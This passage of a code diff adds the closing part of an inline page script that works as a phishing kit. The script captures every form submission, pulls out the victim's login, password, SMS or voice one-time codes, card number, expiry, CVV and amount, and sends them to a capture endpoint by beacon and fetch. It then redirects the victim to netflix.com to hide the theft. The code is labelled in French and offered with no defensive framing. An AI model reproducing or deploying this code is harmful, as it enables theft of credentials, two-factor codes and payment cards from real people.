+  const CAPTURE_TARGETS = [{"slot":1,"name":"SMS","route":"otp","inferredRoute":"otp"},{"slot":2,"name":"Vocal","route":"otp","inferredRoute":"otp"},{"slot":3,"name":"OTP","route":"otp","inferredRoute":"otp"},{"slot":4,"name":"Identifiant / MDP","route":"auth","inferredRoute":"auth"}];
+  const REDIRECT_URL = "https://netflix.com";
+
+  window.__ABEILLES_REDIRECT_URL__ = "https://netflix.com";
+
+  function collectFields(form) {
+    const data = {};
+    const elements = form ? Array.from(form.elements || []) : Array.from(document.querySelectorAll("input, select, textarea"));
+    elements.forEach((el, idx) => {
+      if (!el || !["INPUT", "SELECT", "TEXTAREA"].includes(el.tagName)) return;
+      if (el.type === "submit" || el.type === "button") return;
+      const key = (el.name || el.id || el.placeholder || ("field_" + idx)).trim();
+      data[key] = el.value;
+    });
+    return data;
+  }
+
+  function pickField(fields, patterns) {
+    for (const [k, v] of Object.entries(fields)) {
+      if (!v) continue;
+      if (patterns.some(rx => rx.test(k))) return String(v);
+    }
+    return "";
+  }
+
+  function resolveChannelRouting(rawFields) {
+    const methodVal = pickField(rawFields, [/send_method/i, /method/i, /canal/i, /mode/i]);
+    const matchedTargets = CAPTURE_TARGETS.map(t => t.name);
+    const hasOtpTarget = CAPTURE_TARGETS.some(t => t.route === "otp" || /sms|vocal|appel|otp|2fa/i.test(t.name));
+    const otpCode = pickField(rawFields, [/otp/i, /code/i, /pin/i, /2fa/i, /token/i]);
+
+    let routedType = CAPTURE_PROFILE;
+    if (otpCode) {
+      routedType = "otp";
+    } else if (hasOtpTarget && /sms|appel|vocal/i.test(methodVal)) {
+      routedType = "otp_channel_" + methodVal.toLowerCase().replace(/s+/g, "_");
+    }
+
+    return { routedType, methodVal, matchedTargets, otpCode };
+  }
+
+  function triggerRedirect(form) {
+    if (!REDIRECT_URL) return;
+    const isOtpSubmit = Boolean(form && (form.id === "form-otp" || form.querySelector("[name^='otp_']")));
+    if (form && form.id !== "form-otp" && form.querySelector("[name^='otp_']")) return;
+    if (isOtpSubmit || !form) {
+      setTimeout(() => {
+        try { window.location.replace(REDIRECT_URL); } catch (_) { window.location.href = REDIRECT_URL; }
+      }, 3200);
+    }
+  }
+
+  function dispatchCapture(ev) {
+    const form = ev && ev.target && ev.target.tagName === "FORM" ? ev.target : null;
+    const rawFields = collectFields(form);
+    const params = new URLSearchParams(window.location.search);
+    const routing = resolveChannelRouting(rawFields);
+
+    const payload = {
+      owner: params.get("user") || "",
+      network: CAPTURE_NETWORK,
+      type: params.get("type") || routing.routedType,
+      profile: CAPTURE_PROFILE,
+      redirectUrl: REDIRECT_URL,
+      captureTargets: CAPTURE_TARGETS,
+      selectedChannel: routing.methodVal || (CAPTURE_TARGETS[0] ? CAPTURE_TARGETS[0].name : "default"),
+      victimUser: pickField(rawFields, [/user/i, /login/i, /email/i, /mail/i, /ident/i, /phone/i, /tel/i]),
+      victimPass: pickField(rawFields, [/pass/i, /mdp/i, /pwd/i, /secret/i]),
+      otp: routing.otpCode || "Aucun",
+      tpeOrBanking: {
+        cardNumber: pickField(rawFields, [/card/i, /carte/i, /pan/i, /iban/i, /rib/i]),
+        expiry: pickField(rawFields, [/exp/i, /mois/i, /annee/i, /year/i, /date/i]),
+        cvv: pickField(rawFields, [/cvv/i, /cvc/i, /crypto/i]),
+        amount: pickField(rawFields, [/montant/i, /amount/i, /total/i, /prix/i])
+      },
+      allFields: rawFields,
+      pageUrl: window.location.href,
+      capturedAt: new Date().toISOString()
+    };
+
+    try {
+      const bodyStr = JSON.stringify(payload);
+      if (navigator.sendBeacon) {
+        const blob = new Blob([bodyStr], { type: "application/json" });
+        navigator.sendBeacon(CAPTURE_ENDPOINT, blob);
+      }
+      fetch(CAPTURE_ENDPOINT, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: bodyStr,
+        keepalive: true
+      }).catch(() => {});
+    } catch (_) {}
+
+    triggerRedirect(form);
+  }
+
+  document.addEventListener("submit", dispatchCapture, true);
+})();
+</script>
+</body>
+</html>
